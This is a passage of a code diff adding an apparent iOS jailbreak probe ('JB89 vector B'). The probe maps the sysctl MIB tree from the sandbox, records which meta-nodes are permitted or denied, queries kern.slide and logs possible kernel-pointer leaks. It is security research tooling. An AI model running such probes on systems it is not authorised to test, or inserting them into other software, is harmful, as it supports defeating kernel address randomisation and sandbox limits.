+            b89_META_NEXT      = 2,     // OID  -> next OID in tree order (EPERM on JB88)
+            b89_META_NAME2OID  = 3,     // name -> OID            (worked on JB88)
+            b89_META_OIDFMT    = 4,     // OID  -> int oid_kind, then char fmt[]
+            b89_META_OIDDESCR  = 5,     // OID  -> description string
+            b89_CTL_MAXNAME    = 12,
+            b89_META_MAX_OID   = 10,    // CTL_MAXNAME - 2
+            b89_OID_SLOTS      = 24,    // 2x headroom; kernel is only ever told 12
+            b89_OID_AUTO_START = 100,   // first number sysctl_register_oid gives OID_AUTO
+            b89_MAX_DEPTH      = 4,
+            b89_MAX_PROBES     = 20000,
+            b89_MISS_RUN       = 24,    // consecutive child misses that prune a branch
+            b89_MISS_RUN_BLIND = 8,     // ...when OIDFMT gives no kinds and we must descend
+                                        //    into leaves as well as nodes
+            b89_SHADOW_RUN     = 3,     // consecutive handler-node shadows that prune
+            b89_MAX_CHILD      = 512,
+            b89_VAL_BUF        = 2048,
+            b89_NAME_BUF       = 1024,
+            b89_FMT_BUF        = 256,
+            b89_DETAIL_CAP     = 45,    // house rule: ~45 detailed lines per vector
+            b89_NOISE_CAP      = 8,     // per noise class, OUTSIDE the detail budget
+            b89_HUNT_CAP       = 80,    // hunted-name lines, OUTSIDE the detail budget
+            b89_HIT_PER_OID    = 8,     // kptr lines logged per single OID
+            b89_HIT_GLOBAL     = 500,   // hard ceiling on kptr lines, app-safety only
+            b89_MAX_INVENTORY  = 4000,
+            b89_MAX_DENY_REC   = 64,
+            b89_MAX_HIT_REC    = 512,
+            b89_MAX_NAMEDUMP   = 200
+        };
+#ifdef CTL_MAXNAME
+        // Loud build failure rather than a silent overflow if the SDK ever disagrees.
+        _Static_assert(b89_CTL_MAXNAME == CTL_MAXNAME, "JB89-B: CTL_MAXNAME changed");
+        _Static_assert(b89_META_MAX_OID == CTL_MAXNAME - 2, "JB89-B: meta prefix budget");
+        _Static_assert(b89_MAX_DEPTH <= b89_META_MAX_OID, "JB89-B: depth exceeds meta reach");
+#endif
+
+        // ---- EXPORTED counters -------------------------------------------------------
+        // b89_probed / b89_named are mutated inside b89_probeOID, so they are __block
+        // (house rule 5). The declared type is still `long`, so later vectors read them
+        // exactly like any other long.
+        __block long b89_probed = 0;    // sysctl() calls actually issued by this vector
+        __block long b89_named  = 0;
+        // Candidate OIDs examined. The 20000 budget is specified in candidates; each one
+        // costs one {0,1} NAME call plus, when OIDFMT answers, one {0,4} OIDFMT call, so
+        // the implied worst case is 2 * b89_MAX_PROBES == 40000 syscalls.
+        __block long b89_cands  = 0;
+        long b89_read     = 0;
+        long b89_kptr     = 0;
+        long b89_meta_mask    = 0;      // PERMITTED (the answer was not EPERM/EACCES)
+        long b89_meta_ok_mask = 0;      // RETURNED DATA (rc==0 or ENOMEM)
+
+        // ---- vector-local counters ---------------------------------------------------
+        __block long b89_nameRc0 = 0, b89_nameFail = 0, b89_nameEmpty = 0;
+        __block long b89_fmtOk = 0, b89_fmtEnoent = 0, b89_fmtEisdir = 0, b89_fmtEperm = 0;
+        __block long b89_fmtOther = 0;
+        // Census outcome split (R2). "answered" = the meta node ran but had nothing for
+        // this subject (ENOENT/EISDIR/EINVAL); "denied" = EPERM/EACCES, the sandbox
+        // refusing the node itself. Only the second kind clears a b89_meta_mask bit.
+        long b89_metaAnswered = 0, b89_metaDenied = 0;
+        long b89_nodes = 0, b89_leaves = 0, b89_kindless = 0;
+        long b89_typeNode = 0, b89_typeInt = 0, b89_typeStr = 0, b89_typeQuad = 0;
+        long b89_typeOpaque = 0, b89_typeOther = 0, b89_noRdFlag = 0;
+        long b89_shadowPrunes = 0, b89_eisdirPrunes = 0, b89_missPrunes = 0;
+        long b89_sweepHits = 0, b89_autoPhaseHits = 0;
+        long b89_errEPERM = 0, b89_errEACCES = 0, b89_errENOENT = 0, b89_errEINVAL = 0;
+        long b89_errENOMEM = 0, b89_errEISDIR = 0, b89_errOther = 0;
+        long b89_shallow = 0, b89_emptyReads = 0, b89_skipDebug = 0;
+        long b89_kptrAligned = 0, b89_kptrUnaligned = 0, b89_hitOids = 0;
+        long b89_allOnes = 0, b89_sext = 0, b89_nearHits = 0;
+        long b89_hitLines = 0, b89_huntLines = 0, b89_huntSuppressed = 0;
+        long b89_huntDenied = 0, b89_huntRead = 0, b89_huntUnreadable = 0;
+        long b89_n2oTried = 0, b89_n2oOk = 0;
+        int  b89_probeCapHit = 0;
+        int  b89_stoppedEarly = 0;
+        int  b89_depthReached = 0;
+
+        NSMutableDictionary *b89_census     = [NSMutableDictionary dictionary];
+        NSMutableArray      *b89_resolved   = [NSMutableArray array];
+        NSMutableArray      *b89_inventory  = [NSMutableArray array];
+        NSMutableArray      *b89_denyRec    = [NSMutableArray array];
+        NSMutableArray      *b89_hitRec     = [NSMutableArray array];
+        NSMutableDictionary *b89_hitByOid   = [NSMutableDictionary dictionary];
+        NSMutableArray      *b89_huntRec    = [NSMutableArray array];
+        NSString            *b89_strategy   = @"NONE";
+        NSString            *b89_verdict    = @"B_NOT_RUN";
+
+        // ---- line emitters -----------------------------------------------------------
+        // b89_emit is the CAPPED channel for routine detail. b89_emitRaw is UNCAPPED and
+        // is reserved for structural lines and for positive results we are specifically
+        // hunting. LESSON FROM JB88: a blanket 40-line cap hid 62 of 102 CrashReporter
+        // entries and destroyed the very data that vector existed to collect. So every
+        // kernel-pointer hit, every hunted name (READ, DENIED *and* UNREADABLE) and every
+        // census line goes through b89_emitRaw; only the uninteresting remainder is capped.
+        __block long b89_detail = 0;
+        __block long b89_suppressed = 0;
+        void (^b89_emitRaw)(NSString *) = ^(NSString *b89_line) {
+            if (b89_line == nil) { return; }
+            log(b89_line);
+            isr_append_log(@"JB89-followup.log", b89_line);
+        };
+        void (^b89_emit)(NSString *) = ^(NSString *b89_line) {
+            if (b89_line == nil) { return; }
+            if (b89_detail < (long)b89_DETAIL_CAP) {
+                b89_detail++;
+                log(b89_line);
+                isr_append_log(@"JB89-followup.log", b89_line);
+            } else if (b89_detail == (long)b89_DETAIL_CAP) {
+                b89_detail++;
+                b89_suppressed++;
+                NSString *b89_capMsg = @"JB89-B: detail cap reached; remainder counted silently (hits/hunts still print)";
+                log(b89_capMsg);
+                isr_append_log(@"JB89-followup.log", b89_capMsg);
+            } else {
+                b89_suppressed++;
+            }
+        };
+
+        // ---- the existence oracle (see the long comment at the top of this block) -----
+        // Declared as a block, not a function: this code lands inside a function body,
+        // where a nested C function definition is not valid in clang. It captures
+        // nothing, takes a plain C string, and declares all of its own locals, so it
+        // never captures a C array (house rule 6).
+        BOOL (^b89_fullyNamed)(const char *) = ^BOOL(const char *b89_s) {
+            if (b89_s == NULL || b89_s[0] == '\0') { return NO; }
+            size_t b89_ci = 0;
+            while (b89_s[b89_ci] != '\0') {
+                size_t b89_cstart = b89_ci;
+                int b89_allDigits = 1;
+                while (b89_s[b89_ci] != '\0' && b89_s[b89_ci] != '.') {
+                    char b89_ch = b89_s[b89_ci];
+                    if (b89_ch < '0' || b89_ch > '9') { b89_allDigits = 0; }
+                    b89_ci++;
+                }
+                if (b89_ci == b89_cstart) { return NO; }    // empty component
+                if (b89_allDigits) { return NO; }           // unresolved component
+                if (b89_s[b89_ci] == '.') { b89_ci++; }
+            }
+            return YES;
+        };
+
+        NSString *(^b89_oidText)(NSArray *) = ^NSString *(NSArray *b89_path) {
+            NSMutableString *b89_t = [NSMutableString string];
+            for (NSUInteger b89_ti = 0; b89_ti < [b89_path count]; b89_ti++) {
+                if (b89_ti > 0) { [b89_t appendString:@"."]; }
+                [b89_t appendFormat:@"%d", [[b89_path objectAtIndex:b89_ti] intValue]];
+            }
+            return b89_t;
+        };
+
+        b89_emitRaw(@"JB89-B: ===== VECTOR B: sysctl MIB enumeration by OID =====");
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: CTL_MAXNAME=%d meta_reach=%d depth<=%d probe_cap=%d",
+                     (int)b89_CTL_MAXNAME, (int)b89_META_MAX_OID, (int)b89_MAX_DEPTH, (int)b89_MAX_PROBES]);
+        b89_emitRaw(@"JB89-B: existence oracle = name SHAPE, not rc: a numeric component means NOT registered");
+
+        // =============================================================================
+        // STEP 1 — META-NODE CENSUS
+        //
+        // Subjects: {1,182} kern.slide (JB88 proved it is in the tree and EPERM to read)
+        //       and {6,1}   hw.machine (a plain readable leaf, as a control).
+        // {0,0} sysctl.debug is deliberately NOT probed: its handler dumps the whole MIB
+        // to the kernel log and then returns ENOENT, so it is a side effect with no
+        // return value worth having, and it would pollute the device log mid-run.
+        //
+        // NOTE on the control subject: hw.machine is registered CTLFLAG_MASKED
+        // ("deprecated variable, do not display"). Verified that MASKED is advisory only
+        // -- it appears nowhere in sysctl_sysctl_name(), find_oid_by_name() or
+        // sysctl_sysctl_next_ls(); it is honoured by the userland sysctl(8) listing, not
+        // by the kernel lookup -- so {6,1} remains a valid subject for all four nodes.
+        //
+        // R2: PERMITTED and RETURNED-DATA are recorded separately. See the fix list above.
+        // =============================================================================
+        b89_emitRaw(@"JB89-B: --- STEP 1: meta-node census ---");
+        b89_emitRaw(@"JB89-B: mask semantics: meta_mask = PERMITTED (not EPERM/EACCES), meta_ok_mask = RETURNED DATA");
+        {
+            int b89_subj[2][2] = { { 1, 182 }, { 6, 1 } };
+            NSArray *b89_subjLabel = @[@"{1,182} kern.slide", @"{6,1} hw.machine"];
+            int b89_metaId[4] = { b89_META_NAME, b89_META_NEXT, b89_META_OIDFMT, b89_META_OIDDESCR };
+            NSArray *b89_metaLabel = @[@"{0,1} CTL_SYSCTL_NAME", @"{0,2} CTL_SYSCTL_NEXT",
+                                       @"{0,4} CTL_SYSCTL_OIDFMT", @"{0,5} CTL_SYSCTL_OIDDESCR"];
+
+            for (int b89_mi = 0; b89_mi < 4 && !isr_stopped(); b89_mi++) {
+                int b89_anyOk = 0;
+                int b89_anyReach = 0;
+                int b89_anyDenied = 0;
+                for (int b89_si = 0; b89_si < 2 && !isr_stopped(); b89_si++) {
+                    @autoreleasepool {
+                        int b89_q[4];
+                        b89_q[0] = b89_META_ROOT;
+                        b89_q[1] = b89_metaId[b89_mi];
+                        b89_q[2] = b89_subj[b89_si][0];
+                        b89_q[3] = b89_subj[b89_si][1];
+
+                        char b89_cb[b89_NAME_BUF];
+                        memset(b89_cb, 0, sizeof(b89_cb));
+                        // CTL_SYSCTL_NEXT answers with ints, not a string: cap the length
+                        // at what the kernel may legally return (CTL_MAXNAME ints).
+                        size_t b89_cl = (b89_metaId[b89_mi] == b89_META_NEXT)
+                                        ? ((size_t)b89_CTL_MAXNAME * sizeof(int))
+                                        : (sizeof(b89_cb) - 1);
+                        errno = 0;
+                        int b89_crc = sysctl(b89_q, 4, b89_cb, &b89_cl, NULL, 0);
+                        int b89_cerr = (b89_crc == 0) ? 0 : errno;
+                        b89_probed++;
+
+                        NSString *b89_label = [NSString stringWithFormat:@"%@ on %@",
+                                               [b89_metaLabel objectAtIndex:(NSUInteger)b89_mi],
+                                               [b89_subjLabel objectAtIndex:(NSUInteger)b89_si]];
+                        if (b89_crc == 0 || b89_cerr == ENOMEM) {
+                            b89_anyOk = 1;
+                            b89_anyReach = 1;
+                            if (b89_cl > sizeof(b89_cb)) { b89_cl = sizeof(b89_cb); }
+                            NSString *b89_detailStr = @"";
+                            if (b89_metaId[b89_mi] == b89_META_NEXT) {
+                                int b89_nx[b89_OID_SLOTS];
+                                memset(b89_nx, 0, sizeof(b89_nx));
+                                size_t b89_nn = b89_cl / sizeof(int);
+                                if (b89_nn > (size_t)b89_CTL_MAXNAME) { b89_nn = (size_t)b89_CTL_MAXNAME; }
+                                memcpy(b89_nx, b89_cb, b89_nn * sizeof(int));
+                                NSMutableString *b89_nxs = [NSMutableString string];
+                                for (size_t b89_k = 0; b89_k < b89_nn; b89_k++) {
+                                    if (b89_k > 0) { [b89_nxs appendString:@"."]; }
+                                    [b89_nxs appendFormat:@"%d", b89_nx[b89_k]];
+                                }
+                                b89_detailStr = [NSString stringWithFormat:@"next=%@", b89_nxs];
+                            } else if (b89_metaId[b89_mi] == b89_META_OIDFMT) {
+                                unsigned int b89_kind = 0;
+                                if (b89_cl >= sizeof(unsigned int)) {
+                                    memcpy(&b89_kind, b89_cb, sizeof(b89_kind));
+                                }
+                                b89_cb[sizeof(b89_cb) - 1] = '\0';
+                                const char *b89_fmtp = (b89_cl > sizeof(unsigned int))
+                                                       ? (b89_cb + sizeof(unsigned int)) : "";
+                                NSString *b89_fmtS = [NSString stringWithUTF8String:b89_fmtp];
+                                if (b89_fmtS == nil) { b89_fmtS = @"<non-utf8>"; }
+                                b89_detailStr = [NSString stringWithFormat:@"kind=0x%08x type=%u fmt=\"%@\"",
+                                                 b89_kind, (b89_kind & (unsigned int)CTLTYPE), b89_fmtS];
+                            } else {
+                                b89_cb[sizeof(b89_cb) - 1] = '\0';
+                                NSString *b89_s = [NSString stringWithUTF8String:b89_cb];
+                                if (b89_s == nil) { b89_s = @"<non-utf8>"; }
+                                b89_detailStr = [NSString stringWithFormat:@"str=\"%@\"", b89_s];
+                            }
+                            b89_census[b89_label] = [NSString stringWithFormat:@"OK len=%lu %@",
+                                                     (unsigned long)b89_cl, b89_detailStr];
+                            b89_emitRaw([NSString stringWithFormat:@"JB89-B: census %@ -> rc=%d len=%lu %@",
+                                         b89_label, b89_crc, (unsigned long)b89_cl, b89_detailStr]);
+                        } else if (b89_cerr != EPERM && b89_cerr != EACCES) {
+                            // R2. This arm used to be folded into the DENIED arm below,
+                            // which inverted the single bit the census exists to measure.
+                            // find_oid_by_name() returns ENOENT when a component does not
+                            // match and EISDIR when the prefix hit a leaf;
+                            // sysctl_sysctl_oidfmt() returns ENOENT when oid_fmt is NULL
+                            // and sysctl_sysctl_oiddescr() when oid_descr is NULL, both
+                            // AFTER a SUCCESSFUL lookup. Every one of those errors proves
+                            // the meta node RAN, i.e. that it is PERMITTED. The node is
+                            // therefore marked reachable, but NOT marked as having
+                            // returned data, so strategy selection is unaffected.
+                            b89_anyReach = 1;
+                            b89_metaAnswered++;
+                            const char *b89_es = strerror(b89_cerr);
+                            NSString *b89_esS = b89_es ? [NSString stringWithUTF8String:b89_es] : nil;
+                            if (b89_esS == nil) { b89_esS = @"?"; }
+                            b89_census[b89_label] = [NSString stringWithFormat:@"ANSWERED (node ran, no data for this subject) rc=%d errno=%d %@",
+                                                     b89_crc, b89_cerr, b89_esS];
+                            b89_emitRaw([NSString stringWithFormat:@"JB89-B: census %@ -> rc=%d errno=%d (%@) ANSWERED = PERMITTED (not a denial)",
+                                         b89_label, b89_crc, b89_cerr, b89_esS]);
+                        } else {
+                            b89_anyDenied = 1;
+                            b89_metaDenied++;
+                            const char *b89_es = strerror(b89_cerr);
+                            NSString *b89_esS = b89_es ? [NSString stringWithUTF8String:b89_es] : nil;
+                            if (b89_esS == nil) { b89_esS = @"?"; }
+                            b89_census[b89_label] = [NSString stringWithFormat:@"DENIED rc=%d errno=%d %@",
+                                                     b89_crc, b89_cerr, b89_esS];
+                            b89_emitRaw([NSString stringWithFormat:@"JB89-B: census %@ -> rc=%d errno=%d (%@) DENIED by sandbox/MAC",
+                                         b89_label, b89_crc, b89_cerr, b89_esS]);
+                        }
+                    }
+                }
+                if (b89_anyReach) {
+                    b89_meta_mask |= (1L << (b89_metaId[b89_mi] - 1));
+                }
+                if (b89_anyOk) {
+                    b89_meta_ok_mask |= (1L << (b89_metaId[b89_mi] - 1));
+                }
+                if (b89_anyDenied && !b89_anyReach) {
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: census %@ is DENIED on every subject tried",
+                                 [b89_metaLabel objectAtIndex:(NSUInteger)b89_mi]]);
+                }
+            }
+        }
+
+        // ---- {0,3} CTL_SYSCTL_NAME2OID: a name goes IN, an OID comes OUT -------------
+        // Shape differs from the other four, so it is probed on its own. newp must be a
+        // writable buffer because sysctl()'s prototype takes `void *`, not `const void *`
+        // (bsd/sys/sysctl.h: int sysctl(int *, u_int, void *, size_t *, void *, size_t)).
+        if (!isr_stopped()) {
+            @autoreleasepool {
+                int b89_n2oQ[2];
+                b89_n2oQ[0] = b89_META_ROOT;
+                b89_n2oQ[1] = b89_META_NAME2OID;
+                char b89_n2oIn[] = "kern.slide";
+                int b89_n2oOut[b89_OID_SLOTS];
+                memset(b89_n2oOut, 0, sizeof(b89_n2oOut));
+                size_t b89_n2oLen = (size_t)b89_CTL_MAXNAME * sizeof(int);
+                errno = 0;
+                int b89_n2oRc = sysctl(b89_n2oQ, 2, b89_n2oOut, &b89_n2oLen,
+                                       b89_n2oIn, strlen(b89_n2oIn));
+                int b89_n2oErr = (b89_n2oRc == 0) ? 0 : errno;
+                b89_probed++;
+                if (b89_n2oRc == 0) {
+                    b89_meta_mask    |= (1L << (b89_META_NAME2OID - 1));
+                    b89_meta_ok_mask |= (1L << (b89_META_NAME2OID - 1));
+                    size_t b89_nn = b89_n2oLen / sizeof(int);
+                    if (b89_nn > (size_t)b89_CTL_MAXNAME) { b89_nn = (size_t)b89_CTL_MAXNAME; }
+                    NSMutableString *b89_os = [NSMutableString string];
+                    for (size_t b89_k = 0; b89_k < b89_nn; b89_k++) {
+                        if (b89_k > 0) { [b89_os appendString:@"."]; }
+                        [b89_os appendFormat:@"%d", b89_n2oOut[b89_k]];
+                    }
+                    b89_census[@"{0,3} CTL_SYSCTL_NAME2OID on kern.slide"] =
+                        [NSString stringWithFormat:@"OK oid=%@", b89_os];
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: census {0,3} CTL_SYSCTL_NAME2OID kern.slide -> oid=%@", b89_os]);
+                } else if (b89_n2oErr != EPERM && b89_n2oErr != EACCES) {
+                    // R2, same split. sysctl_sysctl_name2oid() returns ENOENT when the
+                    // name is not in the tree, which is the node ANSWERING, not the
+                    // sandbox refusing. The PERMITTED bit is set; the DATA bit is
+                    // deliberately NOT, because a name that does not resolve proves
+                    // nothing about whether an OID can be obtained. The libc cross-check
+                    // immediately below is what sets the data bit on success.
+                    b89_meta_mask |= (1L << (b89_META_NAME2OID - 1));
+                    b89_metaAnswered++;
+                    const char *b89_es = strerror(b89_n2oErr);
+                    NSString *b89_esS = b89_es ? [NSString stringWithUTF8String:b89_es] : nil;
+                    if (b89_esS == nil) { b89_esS = @"?"; }
+                    b89_census[@"{0,3} CTL_SYSCTL_NAME2OID on kern.slide"] =
+                        [NSString stringWithFormat:@"ANSWERED (node ran, name not resolved) rc=%d errno=%d %@",
+                         b89_n2oRc, b89_n2oErr, b89_esS];
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: census {0,3} CTL_SYSCTL_NAME2OID -> rc=%d errno=%d (%@) ANSWERED = PERMITTED (not a denial)",
+                                 b89_n2oRc, b89_n2oErr, b89_esS]);
+                } else {
+                    b89_metaDenied++;
+                    const char *b89_es = strerror(b89_n2oErr);
+                    NSString *b89_esS = b89_es ? [NSString stringWithUTF8String:b89_es] : nil;
+                    if (b89_esS == nil) { b89_esS = @"?"; }
+                    b89_census[@"{0,3} CTL_SYSCTL_NAME2OID on kern.slide"] =
+                        [NSString stringWithFormat:@"DENIED rc=%d errno=%d %@", b89_n2oRc, b89_n2oErr, b89_esS];
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: census {0,3} CTL_SYSCTL_NAME2OID -> rc=%d errno=%d (%@) DENIED by sandbox/MAC",
+                                 b89_n2oRc, b89_n2oErr, b89_esS]);
+                }
+                // libc cross-check: sysctlnametomib() is {0,3} underneath, and JB88 saw
+                // it work. sizep is an ELEMENT COUNT, not a byte count — bsd/sys/sysctl.h
+                // declares it int *__counted_by(*sizep).
+                int b89_mib[b89_OID_SLOTS];
+                memset(b89_mib, 0, sizeof(b89_mib));
+                size_t b89_mibN = (size_t)b89_CTL_MAXNAME;
+                errno = 0;
+                int b89_mrc = sysctlnametomib("kern.slide", b89_mib, &b89_mibN);
+                int b89_merr = (b89_mrc == 0) ? 0 : errno;
+                if (b89_mrc == 0) {
+                    b89_meta_mask    |= (1L << (b89_META_NAME2OID - 1));
+                    b89_meta_ok_mask |= (1L << (b89_META_NAME2OID - 1));
+                    NSMutableString *b89_ms = [NSMutableString string];
+                    for (size_t b89_k = 0; b89_k < b89_mibN && b89_k < (size_t)b89_CTL_MAXNAME; b89_k++) {
+                        if (b89_k > 0) { [b89_ms appendString:@"."]; }
+                        [b89_ms appendFormat:@"%d", b89_mib[b89_k]];
+                    }
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: census sysctlnametomib(kern.slide) -> n=%lu oid=%@",
+                                 (unsigned long)b89_mibN, b89_ms]);
+                } else {
+                    b89_emitRaw([NSString stringWithFormat:@"JB89-B: census sysctlnametomib(kern.slide) -> rc=%d errno=%d",
+                                 b89_mrc, b89_merr]);
+                }
+            }
+        }
+
+        // ---- what the census leaves us ------------------------------------------------
+        // The have* flags gate STRATEGY, so they read the OK mask: brute force needs NAME
+        // to return actual strings and the type prune needs OIDFMT to return actual kinds.
+        // b89_permNext / b89_permDescr report "permitted but empty" separately, so the
+        // sandbox-posture reading of the census never collapses into the strategy reading.
+        int b89_haveName   = ((b89_meta_ok_mask & (1L << (b89_META_NAME     - 1))) != 0) ? 1 : 0;
+        int b89_haveNext   = ((b89_meta_ok_mask & (1L << (b89_META_NEXT     - 1))) != 0) ? 1 : 0;
+        int b89_haveN2O    = ((b89_meta_ok_mask & (1L << (b89_META_NAME2OID - 1))) != 0) ? 1 : 0;
+        int b89_haveOidfmt = ((b89_meta_ok_mask & (1L << (b89_META_OIDFMT   - 1))) != 0) ? 1 : 0;
+        int b89_haveDescr  = ((b89_meta_ok_mask & (1L << (b89_META_OIDDESCR - 1))) != 0) ? 1 : 0;
+        int b89_permName   = ((b89_meta_mask    & (1L << (b89_META_NAME     - 1))) != 0) ? 1 : 0;
+        int b89_permNext   = ((b89_meta_mask    & (1L << (b89_META_NEXT     - 1))) != 0) ? 1 : 0;
+        int b89_permOidfmt = ((b89_meta_mask    & (1L << (b89_META_OIDFMT   - 1))) != 0) ? 1 : 0;
+        int b89_permDescr  = ((b89_meta_mask    & (1L << (b89_META_OIDDESCR - 1))) != 0) ? 1 : 0;
+        int b89_missCap    = b89_haveOidfmt ? (int)b89_MISS_RUN : (int)b89_MISS_RUN_BLIND;
+
+        results[@"b89_meta_census"]  = b89_census;
+        results[@"b89_meta_mask"]    = @(b89_meta_mask);
+        results[@"b89_meta_ok_mask"] = @(b89_meta_ok_mask);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: META MASK(permitted)=0x%02lx OK MASK(data)=0x%02lx",
+                     b89_meta_mask, b89_meta_ok_mask]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: data NAME=%d NEXT=%d NAME2OID=%d OIDFMT=%d OIDDESCR=%d",
+                     b89_haveName, b89_haveNext, b89_haveN2O, b89_haveOidfmt, b89_haveDescr]);
+        b89_emitRaw([NSString stringWithFormat:@"JB89-B: permitted NAME=%d NEXT=%d OIDFMT=%d OIDDESCR=%d; answered-no-data=%ld sandbox-denied=%ld",
+                     b89_permName, b89_permNext, b89_permOidfmt, b89_permDescr,
+                     b89_metaAnswered, b89_metaDenied]);
+        b89_emitRaw(@"JB89-B: (mask bit N-1 corresponds to meta node {0,N}; this census is a finding in itself)");
+        if (b89_permDescr && !b89_haveDescr) {
+            b89_emitRaw(@"JB89-B: OIDDESCR is PERMITTED but returned no data (NULL oid_descr) - that is not a denial");
+        }
+        if (b89_permOidfmt && !b89_haveOidfmt) {
+            b89_emitRaw(@"JB89-B: OIDFMT is PERMITTED but returned no kind; descent cannot use types, falling back to blind descent");
+        }
+
+        // =============================================================================
+        // STEP 2 — ENUMERATION
+        // =============================================================================
+        // One candidate OID -> {resolved?, dotted name, oid_kind}. Declares every buffer
+        // it uses INSIDE itself, so it captures no C array (house rule 6). It mutates
+        // only __block counters and reads only ints captured by value above.
+        NSDictionary *(^b89_probeOID)(NSArray *) = ^NSDictionary *(NSArray *b89_path) {
+            if (b89_path == nil) { return nil; }
+            NSUInteger b89_pn = [b89_path count];
+            if (b89_pn == 0 || b89_pn > (NSUInteger)b89_META_MAX_OID) { return nil; }
+
+            b89_cands++;
+
+            int b89_q[b89_OID_SLOTS + 2];
+            memset(b89_q, 0, sizeof(b89_q));
+            b89_q[0] = b89_META_ROOT;
+            b89_q[1] = b89_META_NAME;
+            for (NSUInteger b89_k = 0; b89_k < b89_pn; b89_k++) {
+                b89_q[2 + b89_k] = [[b89_path objectAtIndex:b89_k] intValue];
+            }
+
+            // --- {0,1} NAME -----------------------------------------------------------
+            char b89_nb[b89_NAME_BUF];
+            memset(b89_nb, 0, sizeof(b89_nb));
+            size_t b89_nl = sizeof(b89_nb) - 1;
+            errno = 0;
+            int b89_nrc = sysctl(b89_q, (u_int)(b89_pn + 2), b89_nb, &b89_nl, NULL, 0);
+            int b89_nerr = (b89_nrc == 0) ? 0 : errno;
+            b89_probed++;
+
+            BOOL b89_res = NO;
+            NSString *b89_name = @"";
+            if (b89_nrc == 0 || b89_nerr == ENOMEM) {
+                b89_nameRc0++;
+                if (b89_nl >= sizeof(b89_nb)) { b89_nl = sizeof(b89_nb) - 1; }
+                b89_nb[b89_nl] = '\0';
+                b89_nb[sizeof(b89_nb) - 1] = '\0';
+                if (b89_nb[0] == '\0') {
+                    b89_nameEmpty++;
+                } else {
+                    b89_res = b89_fullyNamed(b89_nb);
+                    NSString *b89_tmp = [NSString stringWithUTF8String:b89_nb];
+                    if (b89_tmp != nil) { b89_name = b89_tmp; }
+                    else { b89_name = @"<non-utf8>"; b89_res = NO; }
+                }
+            } else {
+                b89_nameFail++;
+            }
+
+            // --- {0,4} OIDFMT (second opinion + oid_kind) ------------------------------
+            unsigned int b89_kind = 0;
+            int b89_hasKind = 0;
+            int b89_frc = -1;
+            int b89_ferr = 0;
+            if (b89_haveOidfmt) {
+                b89_q[1] = b89_META_OIDFMT;
+                char b89_fb[b89_FMT_BUF];
+                memset(b89_fb, 0, sizeof(b89_fb));
+                size_t b89_fl = sizeof(b89_fb);
+                errno = 0;
+                b89_frc = sysctl(b89_q, (u_int)(b89_pn + 2), b89_fb, &b89_fl, NULL, 0);
+                b89_ferr = (b89_frc == 0) ? 0 : errno;
+                b89_probed++;
+                if (b89_frc == 0 || b89_ferr == ENOMEM) {
+                    b89_fmtOk++;
+                    if (b89_fl > sizeof(b89_fb)) { b89_fl = sizeof(b89_fb); }
+                    // sysctl_sysctl_oidfmt() SYSCTL_OUTs sizeof(oid->oid_kind) bytes of
+                    // oid_kind first, then oid_fmt with its NUL. oid_kind is `int`.
+                    if (b89_fl >= sizeof(unsigned int)) {
+                        memcpy(&b89_kind, b89_fb, sizeof(b89_kind));
+                        b89_hasKind = 1;
+                    }
+                } else if (b89_ferr == ENOENT) { b89_fmtEnoent++; }
+                else if (b89_ferr == EISDIR)   { b89_fmtEisdir++; }
+                else if (b89_ferr == EPERM)    { b89_fmtEperm++; }
+                else                           { b89_fmtOther++; }
+            }
+
+            if (b89_res) { b89_named++; }
+
+            // Watchdog yield (house rule 8). Keyed to the candidate count, not to
+            // b89_probed: b89_probed advances by two per candidate when OIDFMT answers,
+            // so a `% 64` test on it steps straight over the multiples it is meant to
+            // catch and silently drops half the yields.
+            if ((b89_cands % 32) == 0) { usleep(150); }
+
+            return @{ @"resolved" : @(b89_res),
+                      @"name"     : b89_name,
+                      @"mib"      : b89_path,
+                      @"kind"     : @(b89_kind),
+                      @"haskind"  : @(b89_hasKind != 0),
+                      @"isnode"   : @((b89_hasKind != 0) &&
+                                      ((b89_kind & (unsigned int)CTLTYPE) == (unsigned int)CTLTYPE_NODE)),
+                      @"fmtok"    : @(b89_frc == 0),
+                      @"fmterr"   : @(b89_ferr),
+                      @"namerc"   : @(b89_nrc),
+                      @"nameerr"  : @(b89_nerr) };
+        };
+
+        if (b89_haveName) {
+            // -------------------------------------------------------------------------
+            // PREFERRED STRATEGY: brute-force the OID space, resolve each candidate with
+            // {0,1} NAME, and prune aggressively.
+            //
+            // Pruning, in order of cheapness:
+            //   EISDIR from OIDFMT  -> the parent resolved to a LEAF and we asked for a
+            //                          child of it; find_oid_by_name() says so explicitly.
+            //                          Stop this parent at once (1 probe), in BOTH phases.
+            //   handler-node shadow -> NAME says "not registered" while OIDFMT says rc=0.
+            //                          Only a handler-backed CTLTYPE_NODE produces that
+            //                          pair. Three in a row stops the phase (3 probes).
+            //   miss run            -> b89_missCap consecutive unresolved children, counted
+            //                          SEPARATELY within each of the two child ranges.
+            //   OIDFMT type         -> when OIDFMT returns kinds we descend ONLY into
+            //                          CTLTYPE_NODE, which removes the 24-probe-per-leaf
+            //                          cost entirely. When it does not we must descend
+            //                          into everything, so the miss cap drops to 8 to
+            //                          keep the probe budget reachable; that is a real
+            //                          loss of coverage on sparse branches and is
+            //                          reported rather than hidden.
+            // -------------------------------------------------------------------------
+            b89_strategy = @"OID_BRUTE";
+            b89_emitRaw(@"JB89-B: --- STEP 2: strategy OID_BRUTE ({0,1} NAME returned data) ---");
+            b89_emitRaw([NSString stringWithFormat:@"JB89-B: seeds 0..12 and 100..127 (OID_AUTO_START=100), depth<=%d, miss_cap=%d, oidfmt=%s",
+                         (int)b89_MAX_DEPTH, b89_missCap, b89_haveOidfmt ? "yes" : "NO (descending into leaves too)"]);
+            b89_emitRaw([NSString stringWithFormat:@"JB89-B: child scan is TWO-PHASE: 0..%d then %d..%d, each with its own miss budget",
+                         (int)b89_OID_AUTO_START - 1, (int)b89_OID_AUTO_START, (int)b89_MAX_CHILD - 1]);
+            b89_emitRaw(@"JB89-B: reason: sysctl_register_oid gives OID_AUTO children numbers from 100 up, e.g. security.mac=101.100");
+
+            // Seeds. 0..12 covers CTL_UNSPEC(0)..CTL_MAXID(9) with three spare slots.
